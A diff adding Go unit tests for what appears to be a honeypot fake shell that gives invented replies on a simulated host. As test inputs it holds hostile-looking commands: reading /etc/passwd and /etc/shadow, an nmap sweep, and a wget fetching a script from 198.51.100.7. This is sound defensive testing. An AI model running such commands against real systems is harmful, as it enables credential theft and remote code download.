@@ -1,0 +1,65 @@
+package persona
+
+import (
+	"strings"
+	"testing"
+)
+
+func TestEveryKnownCommandIsAnswered(t *testing.T) {
+	sh := Shell{Hostname: "srv-prod-01", Username: "deploy"}
+	for _, cmd := range KnownCommands() {
+		out, _ := sh.Respond(cmd + " /etc/passwd")
+		if strings.Contains(out, "command not found") {
+			t.Errorf("%s is listed as known but answers %q", cmd, out)
+		}
+	}
+	if out, quit := sh.Respond("nmap -sS 10.0.0.0/8"); out != "nmap: command not found\n" || quit {
+		t.Errorf("unknown command: %q, quit=%v", out, quit)
+	}
+}
+
+func TestTheSameHostForEveryUser(t *testing.T) {
+	root := Shell{Hostname: "srv-prod-01", Username: "root"}
+	user := Shell{Hostname: "srv-prod-01", Username: "deploy"}
+	for _, cmd := range []string{"hostname", "uname -a", "cat /etc/passwd", "cat /etc/hostname", "uptime"} {
+		a, _ := root.Respond(cmd)
+		b, _ := user.Respond(cmd)
+		if a != b {
+			t.Errorf("%q differs by user: %q vs %q", cmd, a, b)
+		}
+	}
+	for cmd, want := range map[string][2]string{
+		"whoami": {"root\n", "deploy\n"},
+		"pwd":    {"/root\n", "/home/deploy\n"},
+	} {
+		a, _ := root.Respond(cmd)
+		b, _ := user.Respond(cmd)
+		if a != want[0] || b != want[1] {
+			t.Errorf("%s: %q, %q; want %q, %q", cmd, a, b, want[0], want[1])
+		}
+	}
+	if !strings.HasPrefix(root.Prompt(), "root@srv-prod-01:") || !strings.HasPrefix(user.Prompt(), "deploy@srv-prod-01:") {
+		t.Errorf("prompts: %q, %q", root.Prompt(), user.Prompt())
+	}
+}
+
+func TestDefaultsAndQuitting(t *testing.T) {
+	var sh Shell
+	if p := sh.Prompt(); p != "user@srv:~$ " {
+		t.Errorf("zero-value prompt %q", p)
+	}
+	for _, q := range []string{"exit", "logout", "quit"} {
+		if _, quit := sh.Respond(q); !quit {
+			t.Errorf("%s does not end the session", q)
+		}
+	}
+	if out, quit := sh.Respond("   "); out != "" || quit {
+		t.Errorf("blank line: %q %v", out, quit)
+	}
+	if out, _ := sh.Respond("cat /etc/shadow"); !strings.Contains(out, "Permission denied") {
+		t.Errorf("shadow: %q", out)
+	}
+	if out, _ := sh.Respond("wget http://198.51.100.7/x.sh"); !strings.Contains(out, "unable to resolve") {
+		t.Errorf("wget fetched something: %q", out)
+	}
+}
